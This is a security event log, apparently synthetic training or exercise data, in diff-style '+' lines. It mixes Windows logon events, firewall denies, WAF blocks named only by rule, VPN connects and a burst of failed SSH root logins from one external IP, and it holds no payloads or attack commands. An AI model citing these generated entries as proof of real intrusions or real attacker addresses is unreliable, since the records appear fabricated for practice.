+2026-12-12T03:41:22Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T03:43:45Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Process=User32
+2026-12-12T03:44:22Z EDR host=WS-MKT-09 alert="Adware detected: BrowserToolbar" action=quarantined severity=low file=C:\Users\n.lysenko\AppData\toolbar.exe
+2026-12-12T03:44:59Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=11 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T03:45:04Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=v.tkachenko SourceIp=10.10.2.52 Process=User32
+Dec 12 03:45:41 gitlab-01 sshd[10019]: Accepted publickey for deploy from 10.10.3.5 port 43968 ssh2
+Dec 12 03:45:45 web-02 CRON[19970]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T03:46:37Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.52 Process=User32
+2026-12-12T03:46:57Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=r.vovk
+2026-12-12T03:48:26Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T03:48:35Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Process=User32
+2026-12-12T03:49:02Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+Dec 12 03:49:43 web-02 systemd[1]: Started Session 301 of user deploy.
+2026-12-12T03:50:10Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T03:51:12Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=s.moroz
+2026-12-12T03:51:21Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.61 Process=User32
+2026-12-12T03:51:25Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=2 TargetUser=r.vovk
+2026-12-12T03:52:00Z VPN host=vpn-gw-02 event=connect user=n.lysenko src=93.48.88.4 result=success
+2026-12-12T03:52:38Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=o.hrytsenko SourceIp=10.10.2.14 Process=User32
+2026-12-12T03:52:49Z WAF host=waf-02 action=BLOCK rule="Log4Shell probe" src=198.235.24.9 uri=/api/login
+Dec 12 03:53:45 gitlab-01 CRON[24945]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T03:58:15Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T03:58:49Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=l.ivanova
+Dec 12 03:59:04 gitlab-01 systemd[1]: Started Session 921 of user deploy.
+2026-12-12T03:59:57Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.52 Process=User32
+2026-12-12T04:01:07Z Firewall host=fw-edge-02 action=DENY src=179.43.180.108 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T04:01:11Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4634 LogonType=3 TargetUser=r.vovk
+2026-12-12T04:01:13Z Firewall host=fw-edge-02 action=DENY src=193.142.146.35 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T04:01:45Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=2 TargetUser=k.savchuk
+2026-12-12T04:01:57Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4625 LogonType=2 TargetUser=o.hrytsenko SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:02:12Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=o.hrytsenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:02:14Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4625 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:02:23Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=2 TargetUser=k.savchuk
+2026-12-12T04:02:29Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:02:31Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+2026-12-12T04:02:46Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T04:02:59Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4634 LogonType=3 TargetUser=o.hrytsenko
+Dec 12 04:03:10 gitlab-01 CRON[19673]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:03:49Z VPN host=vpn-gw-02 event=connect user=r.vovk src=93.217.89.78 result=success
+2026-12-12T04:05:06Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=5900 proto=tcp
+Dec 12 04:05:11 bastion-02 CRON[25136]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:05:21Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T04:05:42Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=11 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:06:39Z Firewall host=fw-edge-02 action=DENY src=141.98.11.70 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T04:09:34Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=3 TargetUser=v.tkachenko
+Dec 12 04:09:40 bastion-02 systemd[1]: Started Session 714 of user deploy.
+Dec 12 04:09:59 gitlab-01 sshd[14448]: Accepted publickey for deploy from 10.10.3.5 port 57410 ssh2
+2026-12-12T04:10:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=5 TargetUser=svc_backup SourceIp=- Process=Advapi
+2026-12-12T04:10:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4672 SubjectUser=svc_backup Privileges=SeBackupPrivilege,SeRestorePrivilege
+2026-12-12T04:10:37Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.61 Process=User32
+2026-12-12T04:11:05Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=n.lysenko SourceIp=10.10.2.52 Process=User32
+2026-12-12T04:11:40Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=v.tkachenko SourceIp=10.10.2.29 Process=User32
+2026-12-12T04:12:23Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=11 TargetUser=n.lysenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:12:51Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=3 TargetUser=s.moroz
+2026-12-12T04:13:03Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T04:13:03Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=179.43.180.108 uri=/api/login
+2026-12-12T04:13:42Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=o.hrytsenko
+2026-12-12T04:13:54Z VPN host=vpn-gw-02 event=connect user=n.lysenko src=93.138.252.43 result=success
+2026-12-12T04:14:16Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=2 TargetUser=r.vovk SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:14:29Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=2 TargetUser=o.hrytsenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:14:41Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=n.lysenko SourceIp=10.10.2.29 Process=User32
+2026-12-12T04:15:36Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=179.43.180.108 uri=/api/login
+Dec 12 04:16:12 bastion-02 sshd[28790]: Accepted publickey for deploy from 10.10.3.5 port 45285 ssh2
+2026-12-12T04:16:21Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4634 LogonType=11 TargetUser=n.lysenko
+2026-12-12T04:16:48Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=k.savchuk
+2026-12-12T04:18:22Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T04:18:31Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.52 Process=User32
+2026-12-12T04:18:42Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=3 TargetUser=r.vovk
+Dec 12 04:18:43 gitlab-01 CRON[29166]: (root) CMD (/usr/local/bin/backup-db.sh)
+Dec 12 04:18:54 bastion-02 CRON[2482]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:19:22Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=445 proto=tcp
+Dec 12 04:19:23 web-02 CRON[11240]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:19:38Z VPN host=vpn-gw-02 event=connect user=v.tkachenko src=93.31.120.146 result=success
+2026-12-12T04:20:03Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.14 Process=User32
+2026-12-12T04:20:45Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=2 TargetUser=s.moroz
+Dec 12 04:20:46 bastion-02 CRON[12877]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:21:22Z VPN host=vpn-gw-02 event=connect user=o.hrytsenko src=93.123.145.184 result=success
+2026-12-12T04:21:48Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=11 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+Dec 12 04:21:49 web-02 sshd[26001]: Accepted publickey for deploy from 10.10.3.5 port 51205 ssh2
+Dec 12 04:21:52 bastion-02 CRON[21536]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:23:21Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=3 TargetUser=n.lysenko SourceIp=10.10.2.29 Process=User32
+2026-12-12T04:23:37Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T04:23:48Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=2 TargetUser=n.lysenko
+2026-12-12T04:24:58Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T04:25:04Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=s.moroz SourceIp=10.10.2.61 Process=User32
+Dec 12 04:25:11 gitlab-01 systemd[1]: Started Session 683 of user deploy.
+Dec 12 04:25:28 bastion-02 CRON[7392]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:26:02Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T04:26:29Z VPN host=vpn-gw-02 event=connect user=k.savchuk src=93.59.111.86 result=success
+2026-12-12T04:27:01Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:27:22Z WAF host=waf-02 action=BLOCK rule="SQLi attempt" src=45.95.147.22 uri=/api/login
+2026-12-12T04:27:30Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:27:58Z WAF host=waf-02 action=BLOCK rule="Log4Shell probe" src=198.235.24.9 uri=/api/login
+2026-12-12T04:28:53Z WAF host=waf-02 action=BLOCK rule="SQLi attempt" src=92.63.197.61 uri=/api/login
+2026-12-12T04:29:10Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=11 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:29:24Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=3 TargetUser=n.lysenko SourceIp=10.10.2.14 Process=User32
+2026-12-12T04:29:34Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.61 Process=User32
+2026-12-12T04:29:34Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=23 proto=tcp
+Dec 12 04:29:38 gitlab-01 CRON[15591]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:30:13Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.14 Process=User32
+2026-12-12T04:31:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=o.hrytsenko
+2026-12-12T04:31:29Z Firewall host=fw-edge-02 action=DENY src=193.142.146.35 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T04:31:40Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=198.235.24.9 uri=/api/login
+2026-12-12T04:32:43Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=3 TargetUser=o.hrytsenko
+2026-12-12T04:33:12Z WAF host=waf-02 action=BLOCK rule="Path traversal" src=92.63.197.61 uri=/api/login
+2026-12-12T04:33:58Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.52 Process=User32
+2026-12-12T04:34:22Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=11 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:34:23Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=11 TargetUser=n.lysenko
+Dec 12 04:36:36 web-02 CRON[12315]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:37:09Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4625 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:37:12Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=2 TargetUser=k.savchuk
+2026-12-12T04:37:24Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:37:45Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:38:37Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T04:38:52Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Process=User32
+Dec 12 04:39:13 web-02 CRON[14800]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:39:58Z VPN host=vpn-gw-02 event=connect user=n.lysenko src=93.40.31.202 result=success
+2026-12-12T04:40:24Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4634 LogonType=11 TargetUser=v.tkachenko
+2026-12-12T04:40:31Z VPN host=vpn-gw-02 event=connect user=r.vovk src=93.193.119.135 result=success
+2026-12-12T04:41:04Z Firewall host=fw-edge-02 action=DENY src=179.43.180.108 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T04:42:16Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=2 TargetUser=r.vovk
+2026-12-12T04:42:37Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=3 TargetUser=r.vovk
+2026-12-12T04:43:09Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=3 TargetUser=s.moroz SourceIp=10.10.2.14 Process=User32
+Dec 12 04:43:13 bastion-02 CRON[11603]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T04:43:20Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+Dec 12 04:43:37 bastion-02 systemd[1]: Started Session 631 of user deploy.
+2026-12-12T04:43:48Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=11 TargetUser=l.ivanova
+2026-12-12T04:44:13Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=3 TargetUser=k.savchuk
+2026-12-12T04:44:23Z Firewall host=fw-edge-02 action=DENY src=92.63.197.61 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T04:45:09Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=5900 proto=tcp
+2026-12-12T04:45:25Z VPN host=vpn-gw-02 event=connect user=o.hrytsenko src=93.196.250.221 result=success
+2026-12-12T04:46:18Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=11 TargetUser=r.vovk
+2026-12-12T04:47:48Z Firewall host=fw-edge-02 action=DENY src=141.98.11.70 dst=203.0.113.20 dport=445 proto=tcp
+2026-12-12T04:48:22Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.61 Process=User32
+2026-12-12T04:48:39Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:48:46Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=179.43.180.108 uri=/api/login
+2026-12-12T04:49:39Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:50:17Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4625 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:50:23Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4625 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:50:32Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=2 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:50:35Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=92.63.197.61 uri=/api/login
+2026-12-12T04:50:38Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:50:51Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4625 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:50:58Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.14 Process=User32
+2026-12-12T04:51:06Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=2 TargetUser=k.savchuk SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:51:22Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:51:27Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4625 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:51:42Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=2 TargetUser=n.lysenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:52:01Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4634 LogonType=2 TargetUser=n.lysenko
+2026-12-12T04:52:02Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4625 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T04:52:17Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:52:19Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=2 TargetUser=r.vovk SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:52:40Z Firewall host=fw-edge-02 action=DENY src=198.235.24.9 dst=203.0.113.20 dport=23 proto=tcp
+2026-12-12T04:53:19Z WAF host=waf-02 action=BLOCK rule="XSS attempt" src=198.235.24.9 uri=/api/login
+2026-12-12T04:54:04Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=v.tkachenko SourceIp=10.10.2.14 Process=User32
+2026-12-12T04:55:32Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4634 LogonType=3 TargetUser=k.savchuk
+2026-12-12T04:56:00Z WAF host=waf-02 action=BLOCK rule="SQLi attempt" src=141.98.11.70 uri=/api/login
+2026-12-12T04:56:54Z WAF host=waf-02 action=BLOCK rule="Log4Shell probe" src=92.63.197.61 uri=/api/login
+2026-12-12T04:58:57Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=11 TargetUser=r.vovk SourceIp=127.0.0.1 Process=User32
+2026-12-12T04:59:11Z Firewall host=fw-edge-02 action=DENY src=193.142.146.35 dst=203.0.113.20 dport=445 proto=tcp
+Dec 12 05:00:00 web-02 sshd[11285]: Failed password for root from 45.95.147.22 port 59753 ssh2
+Dec 12 05:00:05 web-02 sshd[23031]: Failed password for root from 45.95.147.22 port 52384 ssh2
+Dec 12 05:00:10 web-02 sshd[26474]: Failed password for root from 45.95.147.22 port 42404 ssh2
+Dec 12 05:00:15 web-02 sshd[25373]: Failed password for root from 45.95.147.22 port 57325 ssh2
+Dec 12 05:00:20 web-02 sshd[16548]: Failed password for root from 45.95.147.22 port 53401 ssh2
+Dec 12 05:00:25 web-02 sshd[4486]: Failed password for root from 45.95.147.22 port 33062 ssh2
+Dec 12 05:00:30 web-02 sshd[20679]: Failed password for root from 45.95.147.22 port 46970 ssh2
+Dec 12 05:00:35 web-02 sshd[24676]: Failed password for root from 45.95.147.22 port 38589 ssh2
+Dec 12 05:00:40 web-02 sshd[28285]: Failed password for root from 45.95.147.22 port 59728 ssh2
+Dec 12 05:00:45 web-02 sshd[4415]: Failed password for root from 45.95.147.22 port 51584 ssh2
+Dec 12 05:00:50 web-02 sshd[24634]: Failed password for root from 45.95.147.22 port 59155 ssh2
+Dec 12 05:00:55 web-02 sshd[25377]: Failed password for root from 45.95.147.22 port 58084 ssh2
+Dec 12 05:01:00 web-02 sshd[9354]: Failed password for root from 45.95.147.22 port 43683 ssh2
+Dec 12 05:01:05 web-02 sshd[25344]: Failed password for root from 45.95.147.22 port 46287 ssh2
+Dec 12 05:01:10 web-02 sshd[7196]: Failed password for root from 45.95.147.22 port 57398 ssh2
+Dec 12 05:01:15 web-02 sshd[25388]: Failed password for root from 45.95.147.22 port 42405 ssh2
+Dec 12 05:01:19 web-02 CRON[26731]: (root) CMD (/usr/local/bin/backup-db.sh)
+Dec 12 05:01:20 web-02 sshd[10837]: Failed password for root from 45.95.147.22 port 44852 ssh2
+Dec 12 05:01:25 web-02 sshd[4507]: Failed password for root from 45.95.147.22 port 55030 ssh2
+2026-12-12T05:01:48Z Firewall host=fw-edge-02 action=DENY src=193.142.146.35 dst=203.0.113.20 dport=3389 proto=tcp
+2026-12-12T05:02:41Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=3 TargetUser=n.lysenko
+2026-12-12T05:03:22Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4625 LogonType=2 TargetUser=o.hrytsenko SourceIp=127.0.0.1 Status=0xC000006A
+Dec 12 05:03:36 gitlab-01 sshd[8156]: Accepted publickey for deploy from 10.10.3.5 port 54949 ssh2
+2026-12-12T05:03:37Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=2 TargetUser=o.hrytsenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T05:03:45Z VPN host=vpn-gw-02 event=connect user=r.vovk src=93.194.109.183 result=success
+2026-12-12T05:03:51Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+2026-12-12T05:04:05Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=3 TargetUser=n.lysenko
+2026-12-12T05:04:06Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=3 TargetUser=l.ivanova SourceIp=10.10.2.52 Process=User32
+Dec 12 05:05:14 web-02 CRON[8294]: (root) CMD (/usr/local/bin/backup-db.sh)
+2026-12-12T05:06:15Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.52 Process=User32
+2026-12-12T05:06:31Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4625 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Status=0xC000006A
+2026-12-12T05:06:46Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4624 LogonType=2 TargetUser=l.ivanova SourceIp=127.0.0.1 Process=User32
+2026-12-12T05:06:57Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.52 Process=User32
+2026-12-12T05:07:03Z WinEventLog host=WS-MKT-09 HostIp=10.10.2.29 EventID=4634 LogonType=3 TargetUser=l.ivanova
+2026-12-12T05:07:06Z VPN host=vpn-gw-02 event=connect user=l.ivanova src=93.224.82.123 result=success
+2026-12-12T05:07:09Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4634 LogonType=3 TargetUser=s.moroz
+2026-12-12T05:07:24Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4624 LogonType=11 TargetUser=v.tkachenko SourceIp=127.0.0.1 Process=User32
+2026-12-12T05:07:35Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=2 TargetUser=s.moroz
+2026-12-12T05:07:49Z WinEventLog host=SQL-02 HostIp=10.10.0.31 EventID=4624 LogonType=2 TargetUser=r.vovk SourceIp=127.0.0.1 Process=User32
+2026-12-12T05:08:03Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=2 TargetUser=s.moroz SourceIp=127.0.0.1 Process=User32
+Dec 12 05:09:06 bastion-02 systemd[1]: Started Session 999 of user deploy.
+2026-12-12T05:09:10Z WinEventLog host=WS-ACC-04 HostIp=10.10.2.14 EventID=4634 LogonType=11 TargetUser=v.tkachenko
+2026-12-12T05:09:41Z WinEventLog host=WS-DEV-02 HostIp=10.10.2.52 EventID=4624 LogonType=3 TargetUser=k.savchuk SourceIp=10.10.2.61 Process=User32
+2026-12-12T05:10:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4624 LogonType=5 TargetUser=svc_backup SourceIp=- Process=Advapi
+2026-12-12T05:10:00Z WinEventLog host=FILE-SRV-01 HostIp=10.10.0.21 EventID=4672 SubjectUser=svc_backup Privileges=SeBackupPrivilege,SeRestorePrivilege
+2026-12-12T05:10:17Z VPN host=vpn-gw-02 event=connect user=s.moroz src=93.143.38.35 result=success
+2026-12-12T05:10:37Z Firewall host=fw-edge-02 action=DENY src=45.95.147.22 dst=203.0.113.20 dport=3389 proto=tcp
+2026-12-12T05:10:48Z WinEventLog host=WS-HR-12 HostIp=10.10.2.61 EventID=4624 LogonType=3 TargetUser=r.vovk SourceIp=10.10.2.14 Process=User32
